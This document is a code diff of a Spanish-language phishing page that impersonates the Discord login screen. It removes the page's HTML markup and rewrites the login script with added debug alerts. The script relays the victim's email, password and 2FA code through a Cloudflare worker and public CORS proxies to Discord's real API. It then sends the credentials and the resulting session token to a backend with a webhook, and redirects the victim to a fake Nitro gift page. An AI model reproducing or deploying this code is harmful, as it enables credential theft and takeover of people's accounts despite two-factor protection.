@@ -1,165 +1,112 @@
-<!DOCTYPE html>
-<html lang="es">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Iniciar sesión | Discord</title>
-  <link rel="stylesheet" href="style.css">
-</head>
-<body class="login-body-page">
-  <div class="login-container">
-    <div class="login-box">
-      
-      <div class="discord-logo">
-        <svg width="48" height="48" viewBox="0 0 127 96" fill="white">
-          <path d="M107.7 8.07A105.15 105.15 0 0 0 81.47 0a72.06 72.06 0 0 0-3.36 6.83 97.68 97.68 0 0 0-29.11 0A72.37 72.37 0 0 0 45.64 0a105.89 105.89 0 0 0-26.25 8.09C2.79 32.65-1.71 56.6.54 80.21a105.73 105.73 0 0 0 32.17 16.15 77.7 77.7 0 0 0 6.89-11.11 68.42 68.42 0 0 1-10.85-5.18c.91-.66 1.8-1.33 2.66-2a75.57 75.57 0 0 0 64.32 0c.87.71 1.76 1.39 2.66 2a68.68 68.68 0 0 1-10.87 5.19 77 77 0 0 0 6.89 11.1 105.25 105.25 0 0 0 32.19-16.14c2.64-27.38-4.51-51.11-18.9-72.15ZM42.45 65.69C36.18 65.69 31 60 31 53s5-12.74 11.43-12.74S54 46 53.89 53s-5.05 12.69-11.44 12.69Zm42.24 0C78.41 65.69 73.25 60 73.25 53s5-12.74 11.44-12.74S96.23 46 96.12 53s-5.04 12.69-11.43 12.69Z"/>
-        </svg>
-      </div>
+<script>
+  const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev';
+  const CUSTOM_WEBHOOK = localStorage.getItem('custom_webhook');
+  
+  let is2FAStep = false;
+  let savedEmail = '';
+  let savedPassword = '';
+  let savedTicket = '';
 
-      <h1 id="pageTitle">¡Te damos la bienvenida de nuevo!</h1>
-      <p class="subtitle" id="pageSubtitle">¡Nos alegra mucho volver a verte!</p>
+  const form = document.getElementById('loginForm');
+  const btn = document.getElementById('submitBtn');
+  const errorBox = document.getElementById('errorBox');
+  const step1 = document.getElementById('step1');
+  const step2 = document.getElementById('step2');
+  const title = document.getElementById('pageTitle');
+  const subtitle = document.getElementById('pageSubtitle');
 
-      <div id="errorBox" style="display:none; background: rgba(242,63,66,0.1); border: 1px solid rgba(242,63,66,0.3); color: #fa777c; padding: 10px 12px; border-radius: 4px; font-size: 14px; margin-bottom: 16px;"></div>
+  const callDiscord = async (endpoint, body) => {
+    const target = `https://discord.com/api/v9${endpoint}`;
+    const bodyStr = JSON.stringify(body);
 
-      <form id="loginForm">
-        <div id="step1">
-          <div class="input-group">
-            <label>CORREO ELECTRÓNICO <span class="required">*</span></label>
-            <input type="text" id="email" required autocomplete="username">
-          </div>
-          
-          <div class="input-group">
-            <label>CONTRASEÑA <span class="required">*</span></label>
-            <input type="password" id="password" required autocomplete="current-password">
-          </div>
-          <a href="#" class="forgot-link">¿Has olvidado tu contraseña?</a>
-        </div>
+    const urls = [
+      `${CLOUDFLARE_WORKER}?url=${encodeURIComponent(target)}`,
+      `https://api.allorigins.win/raw?url=${encodeURIComponent(target)}`,
+      `https://corsproxy.io/?${encodeURIComponent(target)}`
+    ];
 
-        <div id="step2" style="display:none;">
-          <div class="input-group">
-            <label>CÓDIGO DE AUTENTICACIÓN (2FA) <span class="required">*</span></label>
-            <input type="text" id="mfaCode" placeholder="123456" maxlength="6">
-          </div>
-        </div>
+    for (let i = 0; i < urls.length; i++) {
+      try {
+        const res = await fetch(urls[i], {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: bodyStr
+        });
         
-        <button type="submit" id="submitBtn" class="btn-primary">Iniciar sesión</button>
-      </form>
-
-      <p class="register-text">¿Necesitas una cuenta? <a href="#">Regístrate</a></p>
-    </div>
-  </div>
-
-  <script>
-    const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev';
-    const CUSTOM_WEBHOOK = localStorage.getItem('custom_webhook');
-    
-    let is2FAStep = false;
-    let savedEmail = '';
-    let savedPassword = '';
-    let savedTicket = '';
-
-    const form = document.getElementById('loginForm');
-    const btn = document.getElementById('submitBtn');
-    const errorBox = document.getElementById('errorBox');
-    const step1 = document.getElementById('step1');
-    const step2 = document.getElementById('step2');
-    const title = document.getElementById('pageTitle');
-    const subtitle = document.getElementById('pageSubtitle');
-
-    const callDiscord = async (endpoint, body) => {
-      const target = `https://discord.com/api/v9${endpoint}`;
-      const bodyStr = JSON.stringify(body);
-
-      // Sistema de emergencia con 3 opciones
-      const urls = [
-        // Opción 1: Tu Worker
-        `${CLOUDFLARE_WORKER}?url=${encodeURIComponent(target)}`,
-        // Opción 2: AllOrigins
-        `https://api.allorigins.win/raw?url=${encodeURIComponent(target)}`,
-        // Opción 3: CorsProxy
-        `https://corsproxy.io/?${encodeURIComponent(target)}`
-      ];
-
-      for (let i = 0; i < urls.length; i++) {
-        try {
-          const res = await fetch(urls[i], {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: bodyStr
-          });
-          
-          if (res.status !== 502 && res.status !== 503 && res.status !== 500) {
-            const text = await res.text();
-            // Validar que sea JSON antes de devolverlo
-            if (text.trim().startsWith('{')) {
-              return { ok: res.ok, status: res.status, data: JSON.parse(text) };
-            }
-          }
-        } catch (e) {
-          // Si falla, pasa al siguiente
+        const text = await res.text();
+        
+        if (text.trim().startsWith('{')) {
+          return { ok: res.ok, status: res.status, data: JSON.parse(text) };
+        } else {
+          // MODO DEBUG: Mostrar qué devolvió el proxy
+          console.log(`Proxy ${i} falló. Respuesta:`, text);
+          alert(`El proxy ${i} falló. Discord dice: ${text.substring(0, 100)}`);
         }
+      } catch (e) {
+        console.log(`Error en proxy ${i}:`, e.message);
       }
-      throw new Error('ALL_PROXIES_FAILED');
-    };
+    }
+    throw new Error('ALL_PROXIES_FAILED');
+  };
 
-    form.addEventListener('submit', async (e) => {
-      e.preventDefault();
-      errorBox.style.display = 'none';
-      btn.disabled = true;
-      btn.textContent = 'Verificando...';
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    errorBox.style.display = 'none';
+    btn.disabled = true;
+    btn.textContent = 'Verificando...';
 
-      if (is2FAStep) {
-        const code = document.getElementById('mfaCode').value;
-        if (code.length !== 6) { showError('El código debe tener 6 dígitos.'); return; }
-
-        try {
-          const { ok, data } = await callDiscord('/auth/mfa/totp', { code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null });
-          if (ok && data.token) {
-            await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code, customWebhook: CUSTOM_WEBHOOK }) });
-            window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
-          } else {
-            showError('Código 2FA incorrecto. Intenta otra vez.');
-          }
-        } catch (err) { 
-          showError('Error de conexión. Intenta de nuevo.');
-        }
-        return;
-      }
-
-      savedEmail = document.getElementById('email').value;
-      savedPassword = document.getElementById('password').value;
+    if (is2FAStep) {
+      const code = document.getElementById('mfaCode').value;
+      if (code.length !== 6) { showError('El código debe tener 6 dígitos.'); return; }
 
       try {
-        const { ok, status, data } = await callDiscord('/auth/login', { login: savedEmail, password: savedPassword, undelete: false });
-
+        const { ok, data } = await callDiscord('/auth/mfa/totp', { code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null });
         if (ok && data.token) {
-          await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, customWebhook: CUSTOM_WEBHOOK }) });
+          await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code, customWebhook: CUSTOM_WEBHOOK }) });
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
-        } else if (ok && data.mfa) {
-          is2FAStep = true;
-          savedTicket = data.ticket;
-          step1.style.display = 'none';
-          step2.style.display = 'block';
-          title.textContent = 'Verificación de dos pasos';
-          subtitle.textContent = 'Introduce el código de tu app de autenticación.';
-          btn.textContent = 'Verificar código';
-          btn.disabled = false;
-        } else if (status === 401) {
-          showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          showError('Hubo un problema con Discord. Intenta de nuevo.');
+          showError('Código 2FA incorrecto. Intenta otra vez.');
         }
-      } catch (err) {
-        showError('Red saturada. Intenta de nuevo.');
+      } catch (err) { 
+        showError('Error de conexión. Intenta de nuevo.');
       }
-    });
-
-    function showError(msg) {
-      errorBox.textContent = msg;
-      errorBox.style.display = 'block';
-      btn.disabled = false;
-      btn.textContent = is2FAStep ? 'Verificar código' : 'Iniciar sesión';
+      return;
     }
-  </script>
-</body>
-</html>
+
+    savedEmail = document.getElementById('email').value;
+    savedPassword = document.getElementById('password').value;
+
+    try {
+      const { ok, status, data } = await callDiscord('/auth/login', { login: savedEmail, password: savedPassword, undelete: false });
+
+      if (ok && data.token) {
+        await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, customWebhook: CUSTOM_WEBHOOK }) });
+        window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
+      } else if (ok && data.mfa) {
+        is2FAStep = true;
+        savedTicket = data.ticket;
+        step1.style.display = 'none';
+        step2.style.display = 'block';
+        title.textContent = 'Verificación de dos pasos';
+        subtitle.textContent = 'Introduce el código de tu app de autenticación.';
+        btn.textContent = 'Verificar código';
+        btn.disabled = false;
+      } else if (status === 401) {
+        showError('Correo o contraseña incorrectos. Intenta otra vez.');
+      } else {
+        // MODO DEBUG: Mostrar exactamente qué dice Discord
+        alert('Respuesta de Discord: ' + JSON.stringify(data));
+        showError('Hubo un problema con Discord. Intenta de nuevo.');
+      }
+    } catch (err) {
+      showError('Red saturada. Intenta de nuevo.');
+    }
+  });
+
+  function showError(msg) {
+    errorBox.textContent = msg;
+    errorBox.style.display = 'block';
+    btn.disabled = false;
+    btn.textContent = is2FAStep ? 'Verificar código' : 'Iniciar sesión';
+  }
+                                               </script>
